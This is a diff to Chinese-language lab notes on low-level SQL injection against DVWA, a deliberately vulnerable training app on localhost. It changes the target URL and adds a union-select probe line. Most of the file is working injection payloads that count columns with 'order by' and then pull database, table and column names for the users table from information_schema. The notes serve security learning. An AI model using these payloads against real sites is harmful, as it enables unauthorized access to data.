@@ -1,6 +1,6 @@
 # DVWA SQL 注入 Low
 ## 环境
-http://127.0.0.1/dvwa/
+http://127.0.0.1/dvwa/vulnerabilities/sqli/
 
 ## 请求
 GET /dvwa/vulnerabilities/sqli/?id=1&Submit=Submit
@@ -11,6 +11,7 @@ GET /dvwa/vulnerabilities/sqli/?id=1&Submit=Submit
 1' order by 1#     #正常
 1' order by 2#     #正常
 1' order by 3#     #报错/可查询的只有两列
+1' union select 1,2#    #两列都正常回显
 1' union select 1,schema_name from information_schema.schemata#
 1' union select 1,table_name from information_schema.tables where table_schema="dvwa"#
 1' union select 1,column_name from information_schema.columns where table_schema="dvwa" and table_name="users"#
